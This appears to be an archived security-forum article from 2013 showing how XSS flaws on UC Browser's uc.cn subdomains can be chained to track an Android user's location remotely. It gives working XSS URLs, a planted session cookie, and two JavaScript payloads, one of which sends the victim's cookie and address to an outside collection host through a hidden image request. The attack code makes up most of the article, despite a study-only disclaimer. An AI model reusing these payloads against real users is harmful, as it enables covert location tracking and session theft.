@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>uc + xss 实现android远程定位追踪</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>uc + xss 实现android远程定位追踪</h1>
+
+<div class="meta">
+
+作者：Yaseng
+
+<br>
+
+发布时间：2013-09-25 21:44:51
+
+<br>
+
+浏览：5559
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">uc + xss 实现android远程定位追踪</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-25 21:44:51</span>
+<span class="meta_comments"><a href="articles-24394.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-5908.html" title="Yaseng" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Yaseng</a></span>
+                        <span class="meta_eyes">5559</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong>1:前言</strong><br>
+&nbsp; &nbsp;当PC时代的辉光逐渐隐入了暮霭，一轮更加炫目的红日正在缓缓升起，时至今日，移动互联网已经成为引领时代发展与前沿技术不断革新的中流砥柱，短短十数年间，手机的兴盛就超出了所有人的预料，大海淘沙，洗尽多少红尘铅华，新的思想，新的技术如雨后春笋般，让人目不暇接。智能化网络、云计算大存储服务、大数据交互技术、3G/4G乃至5G网络等等新技术层出不穷，然而与此同时，一个个新的问题开始逐渐显露出了它的冰山一角,那就是信息交流如此频繁的今天,谁来保护用户的隐私信息安全，本文将通过uc浏览器实现远程定位追踪的案例，展现潜藏在流行应用里面的安全漏洞所造成的危害！<br>
+<strong>2:定位分析</strong><br>
+uc浏览器会使用基站定位当前位置,并在uc乐园(u.uc.cn)显示使用burp抓取uc乐园主页数据分析(<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fyaseng.me%2Fuse-burpsuite-audit-android-app-data.html" target="_blank">http://yaseng.me/use-burpsuite-audit-android-app-data.html</a>)页面，此页面需要cookie登陆验证想要获取 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fu.uc.cn%2F%3Fuc_param_str%3Dsspfligiwinieisive%26amp%3B%26amp%3BgamePage%3D1" target="_blank">http://u.uc.cn/?uc_param_str=ssp ... amp;&amp;gamePage=1</a><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309252144e01ad53ac90c695e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309252144e01ad53ac90c695e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+页面的内容即获取用户位置,由于浏览器的同源策略与登陆验证等<br>
+条件:<br>
+操作.uc.cn cookie<br>
+只能同源获取数据<br>
+<br>
+需求:<br>
+一个u.uc.cn 域下的xss<br>
+一个其他子域的xss<br>
+<br>
+<strong>xss 利用</strong><br>
+<br>
+简单的fuzz了下 *.uc.cn 的xss,正好满足老衲的需求<br>
+xss list<div id="code0"><pre><code class="javascript">xss1:[url]http://epay.uc.cn/index.php?do=%3Cscript%3Ealert%280%29%3C/script%3E[/url]<br>
+xss2:[url]http://u.uc.cn/?uc_param_str=sspfligiwinieisive&amp;amp[/url][/url];r=mood/view&amp;moodId=4439141839360554257&amp;userId=1&amp;msg=&lt;SCRIPT&gt;alert(0)&lt;/SCRIPT&gt;</code></pre></div>简单演示<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/13092521443de32b60c1746849.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/13092521443de32b60c1746849.jpg" class="size-full visible animated" width="386px"></a></div><br>
+<br>
+攻击流程<div id="code1"><pre><code class="javascript">任意html页面iframe xss1 页面加载1.js&nbsp;&nbsp;-&gt; 1.js 设置登陆cookie 并&nbsp;&nbsp;iframe xss2 加载 2.js -&gt; 2.js&nbsp; &nbsp;得到同源的location表单数据 发送到服务端 </code></pre></div>配合xss platform <br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/13092521441df8909d1e8d1a24.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/13092521441df8909d1e8d1a24.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>核心代码</strong><br>
+1.js<div id="code2"><pre><code class="javascript">&nbsp; &nbsp; document.cookie="ly_sess=2634Mq37%2BglvX2pOxslrjS4mqhy3t1YOaF3F5%2BlVTbhz51JLIf6otrhDbSUEshVZ71T%2BAwN%2B%2F4GMlOFnYDkMoCrmQf3bkDrmUG9VDB%2F2jbed5%2BrJFA;path=/;domain=.uc.cn;gamePage=1"<br>
+&nbsp; &nbsp; var b = document.createElement('iframe');b.src='http://u.uc.cn/?uc_param_str=sspfligiwinieisive&amp;&amp;gamePage=1';b.style.display="none"; document.body.appendChild(b);<br>
+&nbsp; &nbsp; var c = document.createElement('iframe');c.src='http://u.uc.cn/?uc_param_str=sspfligiwinieisive&amp;r=mood/view&amp;moodId=4439141839360554257&amp;userId=1&amp;msg=&lt;script src=//www.xxx.com/2.js&gt;&lt;/script&gt;';document.body.appendChild(c);</code></pre></div>2.js(xss platform 模块代码)<div id="code3"><pre><code class="javascript">var b = document.createElement('iframe');<br>
+&nbsp; &nbsp; b.onload = function() {<br>
+&nbsp; &nbsp; var a;<br>
+&nbsp; &nbsp; try {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (document.all) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;a = document.frames["location"].document;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;} else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;a = document.getElementById("location").contentDocument;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var l = a.all.location.value;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (l) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;img = new Image();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;img.src = "http://xxx.sinaapp.com/index.php?do=api&amp;id={projectId}&amp;cookie=" + escape(document.cookie) + "&amp;location=" + escape(window.location.href) + "&amp;top=" + escape(top.location.href) + "&amp;address=" + escape(l);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;img.width = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;img.height = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; } catch(ex) {}<br>
+}<br>
+b.src = '/?uc_param_str=sspfligiwinieisive&amp;&amp;gamePage=1';<br>
+b.id = "location";<br>
+b.style.display = "none";<br>
+document.body.appendChild(b);<br>
+&nbsp; &nbsp; } catch(ex) {<br>
+}<br>
+}<br>
+b.src = '/?uc_param_str=sspfligiwinieisive&amp;&amp;gamePage=1';<br>
+b.id = "location";<br>
+b.style.display = "none";</code></pre></div><strong><br>
+后记</strong><br>
+学无余力，仓促之间，一蹴而就，恐有失偏颇，错漏之处，欢迎指正，对文章所提到之内容，有兴趣者，可自行调试，本文目的在于学习与交流，请勿用作他途！<br>
+<br>
+<br>
+source :<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fyaseng.me%2Fandroid-uc-browser-xss-remote-location.html" target="_blank">http://yaseng.me/android-uc-browser-xss-remote-location.html</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/08_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5908.html"><span>Yaseng</span></a><span class="posts">7篇文章</span><span class="posts">33篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
